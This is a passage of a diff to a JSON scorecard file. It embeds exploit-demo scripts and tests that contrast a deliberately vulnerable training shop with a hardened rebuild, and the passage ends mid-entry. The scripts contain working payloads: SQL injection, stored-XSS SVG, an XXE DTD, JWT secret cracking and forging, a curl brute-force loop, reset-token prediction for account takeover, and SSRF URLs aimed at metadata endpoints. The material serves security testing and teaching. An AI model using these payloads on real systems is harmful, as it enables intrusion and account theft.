           "code": "ROWS[21] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"XFF with a SQL payload\", verdict: \"ALSO succeeds — SQL error/injection\", note: \"A quote in X-Forwarded-For reaches a raw INSERT and raises a SQL error.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, headers: { \"x-forwarded-for\": \"[ip redacted]'\" }, body: { path: \"/\" }, ui: { steps: [\n    { act: termAct(\"1. The tracking endpoint logs the client IP it reads from X-Forwarded-For — a header the client fully controls — straight into a raw INSERT.\",\n        \"curl -s -X POST $OOPSSEC/api/tracking \\\\\\n  -H 'content-type: application/json' \\\\\\n  -H \\\"X-Forwarded-For: [ip redacted]'\\\" \\\\\\n  --data '{\\\"path\\\":\\\"/\\\"}'\",\n        \"500 Internal Server Error\\nSQLITE_ERROR: unrecognized token near \\\"'\\\"   # the quote reached raw SQL\"),\n      wait: 400, caption: \"1. A single quote in X-Forwarded-For breaks the query — the header value is concatenated into a raw INSERT.\" },\n    { request: true, caption: \"2. The same injected request, in a DevTools view: the SQL error confirms injection; a UNION payload then surfaces a secret in /admin/analytics (flag masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin views analytics\", verdict: \"allowed — positive control\", note: \"analytics.adminStats (convex/analytics.ts:32) filters visits by a literal IP substring; logVisit stores the platform-derived IP as data.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]\" }, ui: { url: \"/admin/analytics\", wait: 1800 } });\n  await H.cx(\"rs-attack\", \"admin\", { role: \"IP filter = SQL payload\", verdict: \"refused — literal match, 0 rows, no error\", note: \"A SQL-shaped filter is compared as a plain substring: no injection, no error.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]',(SELECT password))--\" } });\n};",
           "lang": "js",
-          "lineStart": 1206,
-          "lineEnd": 1216,
+          "lineStart": 1392,
+          "lineEnd": 1402,
           "redacted": true
         }
       ],
@@ -2947,8 +3041,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[22] = async (H) => {\n  const sop = \"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\";\n  const pid = await rsFirstProductId(H);\n  await H._oss(\"owner\", { method: \"GET\", path: \"/api/products\" }); // warm\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin lists reviews by author (benign).\", method: \"GET\", path: `/api/admin/reviews?author=${encodeURIComponent(\"bob\")}`, ui: { url: \"/admin/reviews\", wait: 1500 } });\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin opens a list carrying a stored payload\", verdict: \"ALSO succeeds — 2nd-order SQLi\", note: \"A review author stored earlier is concatenated into the admin SQL and fires.\", method: \"GET\", path: `/api/admin/reviews?author=${encodeURIComponent(sop)}`, ui: { url: \"/admin/reviews\", wait: 1500 } });\n  await H._cx(\"mallory\", { kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: \"Great board!\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"reviews.adminList (convex/reviews.ts:58) runs requireAdmin and filters by an EXACT author match; the author was set server-side (:34).\", kind: \"query\", path: \"reviews:adminList\", args: { author: \"anonymous\" }, ui: { url: \"/admin/reviews\", wait: 1500 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A customer calling the admin review list is refused; the stored content is data, never SQL.\", kind: \"query\", path: \"reviews:adminList\", args: { author: sop }, ui: { url: \"/admin/reviews\", wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 847,
-          "lineEnd": 856,
+          "lineStart": 868,
+          "lineEnd": 877,
           "redacted": false
         }
       ],
@@ -3087,8 +3181,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[23] = async (H) => {\n  const prods = await H._oss(\"admin\", { method: \"GET\", path: \"/api/products\" });\n  const list0 = JSON.parse(prods.body || \"{}\");\n  const ossPid = (Array.isArray(list0) ? list0 : list0.products || [])[0]?.id ?? \"any-product\";\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin lists products (admin area)\", verdict: \"succeeds\", note: \"Admin reaches the product admin area.\", method: \"GET\", path: \"/api/admin/products\", ui: { url: \"/admin/products\", wait: 1500 } });\n  const boundary = \"----oss-evidence\";\n  const svg = `<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"><script>alert(1)</script></svg>`;\n  const body = `--${boundary}\\r\\nContent-Disposition: form-data; name=\"image\"; filename=\"x.svg\"\\r\\nContent-Type: image/svg+xml\\r\\n\\r\\n${svg}\\r\\n--${boundary}--\\r\\n`;\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin uploads a scripted SVG\", verdict: \"ALSO succeeds — stored XSS\", note: \"A <script>/onload SVG is accepted and served from the store origin.\", method: \"POST\", path: `/api/admin/products/${ossPid}/image`, contentType: `multipart/form-data; boundary=${boundary}`, body, ui: { url: \"/admin/products\", wait: 1500 } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"products.setImage (convex/products.ts:101) is admin-only and accepts a file only after a magic-byte sniff; an admin uploading a real image is allowed. (setImage needs a storageId; this shows the admin gate open to the admin.)\", kind: \"query\", path: \"products:adminList\", args: {}, ui: { url: \"/admin/products\", wait: 1500 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A non-admin calling products.adminList / setImage is refused; SVG is rejected by the byte sniff even for an admin.\", kind: \"query\", path: \"products:adminList\", args: {}, ui: { url: \"/admin/products\", wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 859,
-          "lineEnd": 870,
+          "lineStart": 880,
+          "lineEnd": 891,
           "redacted": false
         }
       ],
@@ -3227,8 +3321,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[24] = async (H) => {\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin imports a supplier XML\", verdict: \"succeeds\", note: \"Admin imports a benign supplier order.\", method: \"POST\", path: \"/api/admin/suppliers/import-order\", contentType: \"text/xml\", body: `<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>`, ui: { url: \"/admin/suppliers\", wait: 1500 } });\n  const target = path.resolve(\"reference/oopssec-store/flag-xxe.txt\");\n  const xxe = `<?xml version=\"1.0\"?>\\n<!DOCTYPE order [\\n  <!ENTITY xxe SYSTEM \"file://[path redacted]\">\\n]>\\n<order><supplierId>&xxe;</supplierId><orderId>PO-XXE</orderId><total>1</total></order>`;\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin imports an XML with an external entity\", verdict: \"ALSO succeeds — XXE file read\", note: \"The DOCTYPE external entity resolves and a local file is read into the response.\", method: \"POST\", path: \"/api/admin/suppliers/import-order\", contentType: \"text/xml\", body: xxe, ui: { url: \"/admin/suppliers\", wait: 1500 } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"suppliers.importOrder (convex/suppliers.ts:66) is admin-only; a benign flat <order> parses and imports.\", kind: \"mutation\", path: \"suppliers:importOrder\", args: { xml: `<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>` }, ui: { url: \"/admin/suppliers\", wait: 1500 } });\n  await H.cx(\"rs-attack\", \"admin\", { role: \"Admin sends the XXE DTD\", verdict: \"refused — DTDs/entities not allowed\", note: \"Even for an admin, the non-resolving parser (convex/suppliers.ts:27) rejects any DOCTYPE/entity, so no external entity resolves. A non-admin would already be refused with \\\"Forbidden\\\".\", kind: \"mutation\", path: \"suppliers:importOrder\", args: { xml: xxe }, ui: { url: \"/admin/suppliers\", wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 873,
-          "lineEnd": 880,
+          "lineStart": 894,
+          "lineEnd": 901,
           "redacted": true
         }
       ],
@@ -3355,8 +3449,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[25] = async (H) => {\n  const ownerId = await H._ossUserId(\"owner\");\n  const exp = Math.floor(Date.now() / 1000) + 3600;\n  const userTok = forgeHs256({ id: ownerId ?? \"scorecard\", email: OSS_OWNER, role: \"USER\", exp }, \"secret\"); // pragma: allowlist secret — illustrative user token, local only\n  const forged = forgeHs256({ id: ownerId ?? \"scorecard\", email: OSS_OWNER, role: \"ADMIN\", exp }, \"secret\"); // pragma: allowlist secret — the OopsSec guessed JWT secret, local only\n  const decU = jwtDecode(userTok);\n  await H.oss(\"oss-attack\", \"anon\", { role: 'Token forged with the guessed secret \"secret\"', verdict: \"ALSO succeeds — forged token accepted\", note: \"The HS256 secret is guessable, so an attacker mints a valid-signature token and the admin route trusts it (and leaks its flag).\", method: \"GET\", path: \"/api/admin\", cookies: [{ name: \"authToken\", value: forged }], ui: { steps: [\n    { act: panelAct(\"DevTools — Application › Cookies\", \"A normal login stores a session JWT in the authToken cookie\", [ { label: \"Cookie: authToken\", text: `${userTok.slice(0, 32)}…  (HS256 JWT)`, color: \"#67e8f9\" }, { label: \"Note\", text: \"The session is a self-contained HS256 JWT in a readable cookie — not an opaque server session id.\" } ]), caption: \"1. A normal user's session is an HS256 JWT sitting in the authToken cookie.\" },\n    { act: panelAct(\"jwt.io — decoded token\", \"Base64-decode the two JWT segments\", [ { label: \"Header\", text: JSON.stringify(decU.header, null, 2), color: \"#67e8f9\" }, { label: \"Payload\", text: JSON.stringify(decU.payload, null, 2), color: \"#67e8f9\" }, { label: \"Note\", text: 'alg is HS256 (a shared-secret HMAC), and role is USER — if the secret is weak, the token is forgeable.' } ]), caption: \"2. Decoding shows alg: HS256 and role: USER — a shared-secret signature, so a weak secret means forgeable tokens.\" },\n    { act: termAct(\"3. Crack the HS256 secret offline against the token's signature with a small wordlist.\",\n        \"hashcat -a 0 -m 16500 token.jwt rockyou.txt   # JWT HS256\\n# (equivalently: for w in $(head wordlist); do verify-hs256 \\\"$w\\\"; done)\",\n        'Session..........: cracked\\n<token>:secret            # the signing secret is the literal word \"secret\"'),\n      wait: 400, caption: \"3. The secret cracks almost instantly — it is the literal word \\\"secret\\\".\" },\n    { act: termAct(\"4. Re-sign a token with role: ADMIN using the cracked secret.\",\n        \"node forge.js --secret secret --claims '{\\\"role\\\":\\\"ADMIN\\\"}'   # mint a new HS256 JWT\",\n        `authToken=[redacted] 40)}…   # valid signature, role: ADMIN`),\n      wait: 400, caption: \"4. A new token is minted with role: ADMIN and a valid signature under the cracked secret.\" },\n    { request: true, caption: \"5. Sending the forged token to the admin route: GET /api/admin with the authToken cookie is accepted and returns the admin payload — the flag (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is a Clerk RS256 session verified against the Clerk issuer (convex/auth.config.ts); the real admin is allowed.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {}, ui: { url: \"/admin\", wait: 2000 } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Forged HS256 token (no valid Clerk session)\", verdict: \"refused — Unauthorized\", note: \"There is no app JWT secret to guess; Convex only accepts a Clerk-signed RS256 token, so a forged/absent token is unauthenticated.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 1219,
-          "lineEnd": 1240,
+          "lineStart": 1405,
+          "lineEnd": 1426,
           "redacted": true
         }
       ],
@@ -3475,8 +3569,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[26] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Unlimited password guesses crack an account\", verdict: \"ALSO succeeds — no lockout, account cracked\", note: \"The login endpoint never throttles, so a wordlist runs unlimited guesses against a known account until a weak password (sunshine) is found.\", method: \"POST\", path: \"/api/auth/login\", contentType: JSON_CT, body: { email: \"[email redacted]\", password: \"[redacted]\" }, ui: { steps: [ // pragma: allowlist secret — seeded demo account/password, local OopsSec only\n    { goto: \"/news\", wait: 1500, caption: \"1. Recon: a public page leaks user records (emails + password hashes), giving the attacker a target account to crack.\" },\n    { act: panelAct(\"DevTools — Network\", \"Replay POST /api/auth/login with wrong passwords — the server answers 401 every time, with no delay, lockout or CAPTCHA\", [ { label: \"POST /api/auth/login ×N\", text: '{ \"email\": \"[email redacted]\", \"password\": \"[redacted]\" }  → 401', color: \"#fca5a5\" }, { label: \"Note\", text: \"No rate limit and no lockout: thousands of guesses per minute are accepted.\" } ]), caption: \"2. Wrong guesses return 401 with no throttle — the endpoint allows unlimited attempts.\" },\n    { act: termAct(\"3. Run a wordlist against the login endpoint until one guess returns 200.\",\n        \"for p in $(cat rockyou-top.txt); do\\n  curl -s -o /dev/null -w '%{http_code} ' $OOPSSEC/api/auth/login \\\\\\n    -H 'content-type: application/json' \\\\\\n    --data \\\"{\\\\\\\"email\\\\\\\":\\\\\\\"[email redacted]\\\\\\\",\\\\\\\"password\\\\\\\":\\\\\\\"$p\\\\\\\"}\\\"\\ndone\",\n        \"401 401 401 401 401 401 200   <- password found: sunshine\"),\n      wait: 400, caption: \"3. The wordlist finds the password after a run of 401s — no defence ever kicked in. (sunshine is a seeded demo password.)\" },\n    { request: true, caption: \"4. Logging in with the cracked password succeeds and returns the brute-force flag (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"bob\", { role: \"Recipient redeems once\", verdict: \"allowed — normal attempt\", note: \"A single redeem attempt is handled normally (here: an unknown code → generic error), not throttled.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"AAAA-BBBB-CCCC\" } });\n  for (let i = 0; i < 5; i++) await H._cx(\"mallory\", { kind: \"mutation\", path: \"giftCards:redeem\", args: { code: `ZZZZ-0000-00${i}0` } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"6th redeem guess in the window\", verdict: 'refused — \"Too many requests\"', note: \"giftCards.redeem (convex/giftCards.ts:105) rate-limits to 5 / 15 min per user; the 6th guess is refused. Clerk throttles password sign-in itself.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"ZZZZ-0000-0099\" } });\n};",
           "lang": "js",
-          "lineStart": 1243,
-          "lineEnd": 1256,
+          "lineStart": 1429,
+          "lineEnd": 1442,
           "redacted": true
         }
       ],
@@ -3615,8 +3709,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[27] = async (H) => {\n  const tokOf = (raw) => {\n    try {\n      const j = JSON.parse(raw.body || \"{}\");\n      if (j.supportLoginUrl) return j.supportLoginUrl;\n      const t = j.supportToken?.token || j.token || j.accessToken || j.access_token || null;\n      return t ? `/support-login?token=[redacted]}` : null;\n    } catch {\n      return null;\n    }\n  };\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User mints a support token for own session\", verdict: \"succeeds\", note: \"A support-access token is issued; visiting the support-login link lands on the owner's own profile.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: OSS_OWNER }, ui: { url: tokOf, wait: 3000 } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User mints a token for ANOTHER account\", verdict: \"ALSO succeeds — account takeover\", note: \"A token minted for any email logs the attacker in as that account — the support-login link lands on the VICTIM's profile (different account, elevated role).\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@oss.com\" }, ui: { url: tokOf, wait: 3000 } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form (shown here). The real user feature is the authenticated profile (profile.get).\", kind: \"query\", path: \"profile:get\", args: {}, ui: { url: \"/support\", wait: 1600 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the impersonation route\", verdict: \"feature not present — 404\", note: \"No /api/user/support-access or /support-login exists; nothing mints a cross-account session. The /support-login path renders RealSec's not-found page. NOT counted as a control refusing an attack.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@example.com\" }, ui: { url: \"/support-login\", wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 883,
-          "lineEnd": 898,
+          "lineStart": 904,
+          "lineEnd": 919,
           "redacted": true
         }
       ],
@@ -3743,8 +3837,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[28] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"User requests their own reset\", verdict: \"succeeds\", note: \"The forgot-password form returns a generic acknowledgement; the real reset link is emailed.\", method: \"POST\", path: \"/api/auth/forgot-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" }, ui: { steps: [\n    { goto: \"/login/forgot-password\", wait: 1600, caption: \"1. The forgot-password form takes an email and sends a reset link — the intended flow.\" },\n    { request: true, caption: \"2. The response is a generic acknowledgement (but note it also echoes requestedAt).\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Compute the victim's reset token from the leaked timestamp\", verdict: \"ALSO succeeds — account takeover\", note: \"The reset token is md5(email + unixSeconds) and the response leaks requestedAt, so the attacker recomputes the victim's token, resets the password, and logs in.\", method: \"POST\", path: \"/api/auth/forgot-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" }, ui: { steps: [\n    { goto: \"/login/forgot-password\", wait: 1500, caption: \"1. Trigger a reset for the victim (alice@example.com) from the public forgot-password form.\" },\n    { request: true, caption: \"2. The response leaks requestedAt — the exact timestamp the token was derived from.\" },\n    { act: async (page, raw) => {\n        let reqAt = null; try { reqAt = JSON.parse(raw.body || \"{}\").requestedAt; } catch {}\n        const ts = reqAt ? Math.floor(Date.parse(reqAt) / 1000) : Math.floor(Date.now() / 1000);\n        const email = \"alice@example.com\";\n        const token = [redacted] + ts);\n        await renderSectionsHere(page, \"Terminal — local tooling (offline)\", \"The token is md5(email + unixSeconds); the leaked requestedAt gives the seconds\", [\n          { label: \"$\", text: `node -e 'console.log(md5(\"${email}\" + ${ts}))'`, color: \"#67e8f9\" },\n          { label: \"OUTPUT\", text: `${token.slice(0, 8)}…   (full 32-hex reset token — masked)`, color: \"#86efac\" },\n        ]);\n      }, wait: 400, caption: \"3. md5(email + unixSeconds) reproduces the victim's reset token offline (token masked).\" },\n    { act: async (page, raw) => {\n        let reqAt = null; try { reqAt = JSON.parse(raw.body || \"{}\").requestedAt; } catch {}\n        const ts = reqAt ? Math.floor(Date.parse(reqAt) / 1000) : Math.floor(Date.now() / 1000);\n        const email = \"alice@example.com\";\n        const token = [redacted] + ts);\n        const newPw = \"attacker-chosen-pw-\" + ts; // pragma: allowlist secret — ephemeral local reset value\n        // The previous step rendered a panel over about:blank; return to the OSS\n        // origin so these same-origin fetches are not blocked by a null origin.\n        await page.goto(`${OSS}/login`, { waitUntil: \"domcontentloaded\" }).catch(() => {});\n        const rr = await inpageFetch(page, { url: `${OSS}/api/auth/reset-password`, method: \"POST\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ token, password: [redacted] }) });\n        const lr = await inpageFetch(page, { url: `${OSS}/api/auth/login`, method: \"POST\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ email, password: [redacted] }) });\n        await renderSectionsHere(page, \"Terminal — local tooling (offline)\", \"Use the computed token to reset the victim's password, then log in as them\", [\n          { label: \"POST /api/auth/reset-password\", text: `{ \"token\": \"[redacted]\", \"password\": \"[redacted]\" }  → ${rr.status}`, color: \"#fca5a5\" }, // pragma: allowlist secret — placeholder shown in a panel, not a real credential\n          { label: \"POST /api/auth/login (as victim)\", text: `{ \"email\": \"${email}\", \"password\": \"[redacted]\" }  → ${lr.status}`, color: \"#86efac\" }, // pragma: allowlist secret — placeholder shown in a panel, not a real credential\n          { label: \"Result\", text: (lr.status >= 200 && lr.status < 300) ? \"Signed in as the victim with an attacker-chosen password — account taken over.\" : ((lr.body || \"\").slice(0, 120)) },\n        ]);\n      }, wait: 500, caption: \"4. The computed token resets the victim's password; logging in with it takes over the account.\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Probe the reset endpoint\", verdict: \"refused — no token/seed; route absent\", note: \"Password reset is Clerk's reset_password_email_code flow; there is no /api/auth/reset-password that returns a token or timestamp (404).\", method: \"POST\", path: \"/api/auth/reset-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" } });\n};",
           "lang": "js",
-          "lineStart": 1259,
-          "lineEnd": 1296,
+          "lineStart": 1445,
+          "lineEnd": 1482,
           "redacted": true
         }
       ],
@@ -3872,7 +3966,7 @@
         {
           "kind": "test",
           "file": "scripts/attacks/29-server-side-request-forgery.test.mjs",
-          "code": "/**\n * Challenge 29: Server-side request forgery.\n * Writeup: https://koadt.github.io/oss-oopssec-store/posts/ssrf-internal-page-access\n *\n * OopsSec: the support form's screenshot URL is fetched by the server, so it\n * can reach internal pages and return their content.\n * RealSec control: convex/support.ts `submit` only validates that the URL is\n * http(s) and stores it as text; the server never fetches it. No route\n * fetches a user-supplied URL.\n */\nimport { test } from \"node:test\";\nimport assert from \"node:assert/strict\";\nimport { bothTest, convexApi, FLAG_PATTERN, http, httpSkip, newBackend, readRepoFile, rejects, TARGET_URL, walkRepo } from \"./lib.mjs\";\n\nconst base = { email: \"[email redacted]\", title: \"Broken\", description: \"Screenshot attached\" };\n\ntest(\"internal URLs are stored as inert text and never fetched\", async () => {\n  const { api } = await convexApi();\n  const t = await newBackend();\n  const originalFetch = globalThis.fetch;\n  let fetched = 0;\n  globalThis.fetch = async (...a) => { fetched++; return originalFetch(...a); };\n  try {\n    for (const url of [\"$REALSEC/api/csrf\", \"http://[ip redacted]/latest/meta-data/\", \"http://[ip redacted]:22/\"]) {\n      const res = await t.mutation(api.support.submit, { ...base, screenshotUrl: url });\n      assert.equal(res.data.screenshotUrl, url);\n      assert.deepEqual(Object.keys(res.data).sort(), [\"description\", \"email\", \"screenshotUrl\", \"title\"]);\n    }\n  } finally {\n    globalThis.fetch = originalFetch;\n  }\n  assert.equal(fetched, 0, \"the backend fetched a user-supplied URL\");\n});\n\ntest(\"non-http schemes are rejected\", async () => {\n  const { api } = await convexApi();\n  const t = await newBackend();\n  for (const url of [\"file://[path redacted]\", \"gopher://[ip redacted]:6379/_INFO\", \"dict://[ip redacted]:11211/\", \"javascript:alert(1)\", \"not a url\"]) {\n    await rejects(t.mutation(api.support.submit, { ...base, screenshotUrl: url }), \"Screenshot URL must be a valid http(s) URL\");\n  }\n});\n\ntest(\"no server code fetches a URL taken from the request\", () => {\n  assert.doesNotMatch(readRepoFile(\"convex/support.ts\"), /fetch\\(/);\n  for (const file of walkRepo(\"app/api\")) {\n    if (!file.endsWith(\".ts\")) continue;\n    // Strip comments, then every server-side fetch target must be fixed config.\n    const src = readRepoFile(file).replace(/\\/\\*[\\s\\S]*?\\*\\//g, \"\").replace(/\\/\\/.*$/gm, \"\");\n    for (const m of src.matchAll(/fetch\\(([^,)]+)/g)) {\n      assert.match(m[1], /config\\.baseUrl/, `${file} fetches ${m[1]}`);\n    }\n  }\n});\n\ntest(\"the OopsSec internal page is not served\", async (ctx) => {\n  const skip = await httpSkip();\n  if (skip) return ctx.skip(skip);\n  for (const path of [\"/internal\", \"/api/internal/secrets\", \"/monitoring/internal-status\"]) {\n    assert.equal((await http(path)).status, 404, path);\n  }\n});\n\nbothTest(\"the support form does not fetch a caller-chosen internal URL\", async () => {\n  const res = await http(\"/api/support\", {\n    method: \"POST\",\n    headers: { \"content-type\": \"application/json\" },\n    body: JSON.stringify({\n      email: \"[email redacted]\",\n      title: \"Screenshot\",\n      description: \"See the attached screenshot\",\n      screenshotUrl: `${TARGET_URL}/internal`,\n    }),\n  });\n  const json = await res.json().catch(() => null);\n  assert.ok(!json?.data?.screenshotContent, \"the server fetched the URL and returned its content\");\n  assert.doesNotMatch(JSON.stringify(json ?? {}), FLAG_PATTERN, \"flag served\");\n});",
+          "code": "/**\n * Challenge 29: Server-side request forgery.\n * Writeup: https://koadt.github.io/oss-oopssec-store/posts/ssrf-internal-page-access\n *\n * OopsSec: the support form's screenshot URL is fetched by the server, so it\n * can reach internal pages and return their content.\n * RealSec control: convex/support.ts `submit` only validates that the URL is\n * http(s) and stores it as text; the server never fetches it. No route\n * fetches a user-supplied URL.\n */\nimport { test } from \"node:test\";\nimport assert from \"node:assert/strict\";\nimport { bothTest, convexApi, FLAG_PATTERN, http, httpSkip, newBackend, readRepoFile, rejects, TARGET_URL, walkRepo } from \"./lib.mjs\";\n\nconst base = { email: \"[email redacted]\", title: \"Broken\", description: \"Screenshot attached\" };\n\ntest(\"internal URLs are stored as inert text and never fetched\", async () => {\n  const { api } = await convexApi();\n  const t = await newBackend();\n  const originalFetch = globalThis.fetch;\n  let fetched = 0;\n  globalThis.fetch = async (...a) => { fetched++; return originalFetch(...a); };\n  try {\n    for (const url of [\"$REALSEC/api/csrf\", \"http://[ip redacted]/latest/meta-data/\", \"$LOCAL_ORIGIN/\"]) {\n      const res = await t.mutation(api.support.submit, { ...base, screenshotUrl: url });\n      assert.equal(res.data.screenshotUrl, url);\n      assert.deepEqual(Object.keys(res.data).sort(), [\"description\", \"email\", \"screenshotUrl\", \"title\"]);\n    }\n  } finally {\n    globalThis.fetch = originalFetch;\n  }\n  assert.equal(fetched, 0, \"the backend fetched a user-supplied URL\");\n});\n\ntest(\"non-http schemes are rejected\", async () => {\n  const { api } = await convexApi();\n  const t = await newBackend();\n  for (const url of [\"file://[path redacted]\", \"gopher://[ip redacted]:6379/_INFO\", \"dict://[ip redacted]:11211/\", \"javascript:alert(1)\", \"not a url\"]) {\n    await rejects(t.mutation(api.support.submit, { ...base, screenshotUrl: url }), \"Screenshot URL must be a valid http(s) URL\");\n  }\n});\n\ntest(\"no server code fetches a URL taken from the request\", () => {\n  assert.doesNotMatch(readRepoFile(\"convex/support.ts\"), /fetch\\(/);\n  for (const file of walkRepo(\"app/api\")) {\n    if (!file.endsWith(\".ts\")) continue;\n    // Strip comments, then every server-side fetch target must be fixed config.\n    const src = readRepoFile(file).replace(/\\/\\*[\\s\\S]*?\\*\\//g, \"\").replace(/\\/\\/.*$/gm, \"\");\n    for (const m of src.matchAll(/fetch\\(([^,)]+)/g)) {\n      assert.match(m[1], /config\\.baseUrl/, `${file} fetches ${m[1]}`);\n    }\n  }\n});\n\ntest(\"the OopsSec internal page is not served\", async (ctx) => {\n  const skip = await httpSkip();\n  if (skip) return ctx.skip(skip);\n  for (const path of [\"/internal\", \"/api/internal/secrets\", \"/monitoring/internal-status\"]) {\n    assert.equal((await http(path)).status, 404, path);\n  }\n});\n\nbothTest(\"the support form does not fetch a caller-chosen internal URL\", async () => {\n  const res = await http(\"/api/support\", {\n    method: \"POST\",\n    headers: { \"content-type\": \"application/json\" },\n    body: JSON.stringify({\n      email: \"[email redacted]\",\n      title: \"Screenshot\",\n      description: \"See the attached screenshot\",\n      screenshotUrl: `${TARGET_URL}/internal`,\n    }),\n  });\n  const json = await res.json().catch(() => null);\n  assert.ok(!json?.data?.screenshotContent, \"the server fetched the URL and returned its content\");\n  assert.doesNotMatch(JSON.stringify(json ?? {}), FLAG_PATTERN, \"flag served\");\n});",
           "lang": "js",
           "lineStart": 1,
           "lineEnd": 77,
@@ -3883,8 +3977,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[29] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"User files a support ticket with a screenshot link\", verdict: \"succeeds\", note: \"A normal ticket includes an external https screenshot URL; the server previews it.\", method: \"POST\", path: \"/api/support\", contentType: JSON_CT, body: { email: \"[email redacted]\", title: \"Order question\", description: \"Where is my order?\", screenshotUrl: \"https://example.com/screenshot.png\" }, ui: { steps: [\n    { goto: \"/support\", wait: 1600, caption: \"1. The support form takes a screenshot URL and the server fetches it to generate a preview.\" },\n    { request: true, caption: \"2. A normal external https URL is fetched and previewed — the intended feature.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"screenshotUrl → internal URL\", verdict: \"ALSO succeeds — server fetches it (SSRF)\", note: \"The server fetches the attacker-supplied URL and returns its body.\", method: \"POST\", path: \"/api/support\", contentType: JSON_CT, body: { email: \"[email redacted]\", title: \"t\", description: \"d\", screenshotUrl: `${OSS}/internal` }, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"Point screenshotUrl at an internal address the browser could never reach — the server fetches it instead\", [ { label: \"POST /api/support\", text: '{ \"screenshotUrl\": \"$OOPSSEC/internal\", … }', color: \"#fca5a5\" }, { label: \"Note\", text: \"No allow-list or scheme/host check, so the server will fetch any URL — including its own internal pages and cloud metadata endpoints.\" } ]), caption: \"1. Swap the screenshot URL for an internal address; nothing validates the host or scheme.\" },\n    { request: true, caption: \"2. The server fetches the internal page and returns its body to the client — SSRF; the internal content carries the flag (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Valid support ticket\", verdict: \"allowed — positive control\", note: \"support.submit (convex/support.ts:13) stores an http(s) screenshot URL as text and never fetches it.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: \"Need help\", description: \"Order question\", screenshotUrl: \"https://example.com/s.png\" }, ui: { url: \"/support\", wait: 1600 } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"screenshotUrl → file://[path redacted]\", verdict: 'refused — \"valid http(s) URL\" required; never fetched', note: \"A non-http scheme is rejected; even a valid URL is stored as text, so there is no fetch and no SSRF.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: 